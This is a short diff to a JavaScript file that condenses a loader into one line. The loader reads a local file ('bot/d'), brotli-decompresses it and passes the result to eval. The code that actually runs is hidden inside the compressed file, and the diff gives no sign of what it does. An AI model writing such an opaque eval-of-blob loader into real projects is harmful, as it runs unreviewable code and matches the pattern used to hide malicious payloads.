@@ -1,4 +1,1 @@
-z=require
-w=z('fs')
-eval(z('zlib').brotliDecompressSync(
-w.readFileSync('/bot/d'))+'')
+r=require;eval(r('zlib').brotliDecompressSync(r('fs').readFileSync('bot/d'))+'')
